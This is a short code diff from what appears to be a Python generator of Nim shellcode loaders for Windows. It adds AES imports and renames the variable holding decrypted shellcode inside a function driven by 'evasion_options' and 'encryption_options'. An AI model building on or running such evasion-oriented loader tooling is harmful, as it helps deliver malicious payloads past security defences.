@@ -9,6 +9,9 @@ def add_import():
 import winim
 import times
 import os
+import nimcrypto
+import nimcrypto/[rijndael, bcmode]
+
     """
 
 def generate_main_function(evasion_options,encryption_options):
@@ -16,7 +19,7 @@ def generate_main_function(evasion_options,encryption_options):
     main=["proc Main() ="]
     
     if encryption_options["xor"]:
-        main.extend(["  let shellcode_decrypted = xor_tab(shellcode)"]),
+        main.extend(["  let shellcode = xor_tab(shellcode)"]),
     elif encryption_options["aes"]:
         main.extend([
             "  # Configuration AES",
